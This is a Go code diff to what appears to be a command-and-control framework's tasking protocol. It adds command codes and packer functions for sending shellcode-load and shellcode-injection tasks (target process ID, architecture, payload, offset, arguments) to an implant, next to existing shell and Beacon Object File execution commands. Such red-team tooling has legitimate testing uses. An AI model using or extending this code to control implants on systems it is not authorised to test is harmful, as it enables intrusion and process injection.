@@ -35,6 +35,16 @@ const (
 	CmdExit    uint32 = 0x202
 	CmdShell   uint32 = 0x203 // Execute a shell command (cmd.exe /c)
 	CmdInlineExecute uint32 = 0x204 // Execute a Beacon Object File (COFF)
+	CmdShellcodeLoad   uint32 = 0x205 // Load inject/spawn technique PIC
+	CmdShellcodeInject uint32 = 0x206 // Inject shellcode via technique/builtin
+
+	// shellcode-load technique / format
+	ScTechInject uint32 = 0x1
+	ScTechSpawn  uint32 = 0x2
+	ScFmtBin     uint32 = 0x1
+	ScFmtCoff    uint32 = 0x2
+	ScArchX64    uint32 = 0x1
+	ScArchX86    uint32 = 0x2
 
 	// OUTPUT callback types (uplink)
 	CbGood  uint32 = 0x90
@@ -173,6 +183,13 @@ func (p *Packer) AddBytes(data []byte) {
 	p.buf = append(p.buf, data...)
 }
 
+// AddU64LE appends a 64-bit little-endian integer.
+func (p *Packer) AddU64LE(v uint64) {
+	var b [8]byte
+	binary.LittleEndian.PutUint64(b[:], v)
+	p.buf = append(p.buf, b[:]...)
+}
+
 // AddString appends a length-prefixed string (u32 LE + bytes).
 func (p *Packer) AddString(s string, maxLen int) error {
 	if len(s) > maxLen {
@@ -229,6 +246,29 @@ func BuildInlineExecute(object []byte) []byte {
 	pk := NewPacker(8 + len(object))
 	pk.AddU32LE(CmdInlineExecute)
 	pk.AddBytes(object)
+	return pk.Bytes()
+}
+
+// BuildShellcodeLoad packs technique + format + PIC binary.
+func BuildShellcodeLoad(technique, format uint32, binary []byte) []byte {
+	pk := NewPacker(12 + 4 + len(binary))
+	pk.AddU32LE(CmdShellcodeLoad)
+	pk.AddU32LE(technique)
+	pk.AddU32LE(format)
+	pk.AddBytes(binary)
+	return pk.Bytes()
+}
+
+// BuildShellcodeInject packs pid/arch/payload/offset/argv/flags.
+func BuildShellcodeInject(pid, arch uint32, payload []byte, offset uint64, argv []byte, flags uint32) []byte {
+	pk := NewPacker(4 + 8 + 4 + len(payload) + 8 + 4 + len(argv) + 4)
+	pk.AddU32LE(CmdShellcodeInject)
+	pk.AddU32LE(pid)
+	pk.AddU32LE(arch)
+	pk.AddBytes(payload)
+	pk.AddU64LE(offset)
+	pk.AddBytes(argv)
+	pk.AddU32LE(flags)
 	return pk.Bytes()
 }
 
